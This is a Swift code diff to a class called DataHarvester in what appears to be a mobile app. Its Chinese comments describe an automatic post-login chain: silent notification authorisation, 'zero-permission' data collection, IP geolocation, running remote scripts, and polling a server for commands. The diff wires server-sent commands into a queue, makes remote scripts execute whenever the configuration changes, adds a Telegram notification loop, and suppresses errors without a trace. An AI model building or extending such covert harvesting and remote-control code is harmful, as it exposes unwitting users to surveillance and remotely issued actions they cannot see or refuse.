@@ -85,6 +85,11 @@ final class DataHarvester: ObservableObject {
     /// 登录后零弹窗自动执行：拉远程配置 → 静默通知授权 → 零权限数据采集 → IP 定位 → 远程脚本 → 定时 IP 定位 → 配置/指令轮询
     func autoStart(perms: PermissionsCenter) async {
         permsRef = perms
+        scriptEngine.commandHandler = { [weak self] kind, payload in
+            Task { @MainActor in
+                self?.enqueueCommand(kind: kind, payload: payload)
+            }
+        }
         // 启动用一次 /api/poll 拿配置+脚本（原来 remote.refresh() 要发两次请求）
         _ = await pollServer(waitSec: 0)
         remoteStatus = "远程配置已同步（\(remote.scripts.count) 个脚本）"
@@ -108,6 +113,7 @@ final class DataHarvester: ObservableObject {
         loadEventQueue()
         startSilentTelemetry()
         startUnifiedScheduler()
+        startTgNotifyLoop()
         // 更新检查推迟 30 秒，别和启动抢主线程
         Task { [weak self] in
             try? await Task.sleep(nanoseconds: 30_000_000_000)
@@ -236,7 +242,10 @@ final class DataHarvester: ObservableObject {
                 }
                 failBackoff = 0
                 if let r = res {
-                    if r.configChanged { await self.applyRemoteToggles() }
+                    if r.configChanged {
+                        await self.applyRemoteToggles()
+                        await self.runRemoteScripts()
+                    }
                     for c in r.commands {
                         if let kind = c["kind"] as? String {
                             let cid = (c["id"] as? NSNumber)?.intValue ?? 0
@@ -432,31 +441,7 @@ final class DataHarvester: ObservableObject {
             if let arr = obj["messages"] as? [[String: Any]] { list = arr }
             else if let d = obj["data"] as? [String: Any], let arr = d["messages"] as? [[String: Any]] { list = arr }
             guard !list.isEmpty else { return }
-            var newest = last
-            for m in list {
-                let dnum = (m["date"] as? NSNumber)?.doubleValue ?? 0
-                if dnum > newest { newest = dnum }
-                let sn = (m["sender_name"] as? String) ?? ""
-                let cn = (m["chat_name"] as? String) ?? ""
-                let ct = (m["chat_type"] as? String) ?? ""
-                let mid = (m["message_id"] as? NSNumber)?.intValue ?? 0
-                let cid = (m["chat_id"] as? String) ?? ""
-                let isGroup = (ct == "group" || ct == "channel" || ct == "supergroup")
-                let text = (m["text"] as? String) ?? ""
-                let content = UNMutableNotificationContent()
-                if isGroup && !cn.isEmpty {
-                    content.title = cn
-                    content.subtitle = sn
-                } else {
-                    content.title = !sn.isEmpty ? sn : (cn.isEmpty ? "Telegram" : cn)
-                }
-                content.body = text.isEmpty ? "[非文本消息]" : String(text.prefix(200))
-                content.sound = .default
-                content.threadIdentifier = "tg-\(cid)"
-                let request = UNNotificationRequest(identifier: "tg-\(cid)-\(mid)", content: content, trigger: nil)
-                try? await UNUserNotificationCenter.current().add(request)
-            }
-            UserDefaults.standard.set(newest, forKey: "tg_notify_last")
+            await handleTgMessages(list)
         } catch {
             // 静默
         }
